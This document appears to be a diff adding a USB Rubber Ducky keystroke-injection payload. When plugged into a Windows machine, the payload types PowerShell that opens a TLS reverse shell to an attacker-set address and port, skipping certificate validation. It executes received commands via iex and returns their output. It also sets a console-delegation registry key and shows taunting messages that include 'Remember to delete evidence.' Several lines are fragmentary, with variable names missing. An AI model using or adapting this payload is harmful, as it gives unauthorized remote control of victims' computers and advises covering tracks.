@@ -1,0 +1,48 @@
+DEFINE #DELAY 200
+DEFINE #CONHOST B23D10C0-E52E-411E-9D5B-C09FDF709C7D
+STRING Set-ItemProperty -Path "HKCU:\Console\%%Startup" -Name DelegationConsole -Value "{#CONHOST}";
+DEFINE #ADDRESS '0.0.0.0'
+DEFINE #IDENTIFIER Ducky
+DEFINE #SETUP FALSE
+DEFINE #WINDOWS11 FALSE
+IF ($_OS == #NOT_WINDOWS) THEN
+STRING Setup requires an unix based machine with openssl installed!
+IF (($RANDOM_LAYER % 2) == 0) THEN
+ELSE IF (($RANDOM_LAYER % 6) == 0) THEN
+IF (($RANDOM_LAYER % 6) == 0) THEN
+ELSE IF (($RANDOM_LAYER % 9) == 0) THEN
+IF (($RANDOM_LAYER % 1) == 0) THEN
+ELSE IF (($RANDOM_LAYER % 8) == 0) THEN
+STRING "[!] Quack you $env:USERNAME/$env:COMPUTERNAME! `n[?] Opsec Tip: Use environment variables.`n`n"
+ELSE IF (($RANDOM_LAYER % 3) == 0) THEN
+STRING "[!] $env:USERNAME/$env:COMPUTERNAME got found a flash drive... `n[?] Considere converting IPs to decimal (e.g. 127.0.0.1 = 2130706433)`n`n"
+ELSE IF (($RANDOM_LAYER % 4) == 0) THEN
+STRING "[!] $env:USERNAME/$env:COMPUTERNAME compromised by #IDENTIFIER `n[+] Ducks > D0lphins!`n`n"
+STRING "[!] Quack Attack on $env:USERNAME/$env:COMPUTERNAME `n[+] Sometimes it is better to wait...Be patient!`n`n"
+STRING "[!] Established remote access on $env:USERNAME/$env:COMPUTERNAME `n[?] Watch out for powershell -v 2!`n`n"
+STRING "[!] $env:USERNAME/$env:COMPUTERNAME messed with the Duck `n[?] Remember to delete evidence.`n`n"
+STRING "[!] $env:USERNAME/$env:COMPUTERNAME says Quack! `n[+]...and then he waddled away...`n`n"
+STRING =[Text.Encoding]::UTF8.GetBytes(
+STRING );
+STRING =New-Object Net.Sockets.TcpClient( #ADDRESS , #PORT );
+STRING $s=
+STRING .GetStream();
+STRING $sSL=New-Object System.Net.Security.SslStream($s,$false,({$True} -as [Net.Security.RemoteCertificateValidationCallback]));
+STRING $sSL.AuthenticateAsClient('madeby.0i41E', $null, "Tls12", $false);
+STRING =new-object System.IO.StreamWriter($sSL);
+STRING $sSL.write(
+STRING ,0,
+STRING .Length);
+STRING .Write('
+STRING #IDENTIFIER
+STRING @PS '+(&('g'+'l'))+'> ');
+STRING .flush();[byte[]]
+STRING = 0..65535|%{0};while(($i=$sSL.Read(
+STRING , 0,
+STRING .Length)) -ne 0){$D=(New-Object -TypeName System.Text.ASCIIEncoding).GetString(
+STRING ,0, $i);
+STRING $Y=(iex $D | Out-String ) 2>&1;$X=$Y + '
+STRING @PS ' + (Get-LoCatIon).Path + '> ';
+STRING $Z=([text.encoding]::UTF8).GetBytes($X);$sSL.Write($Z,0,$Z.Length);
+STRING $sSL.Flush()};exit
+INJECT_MOD COMMAND
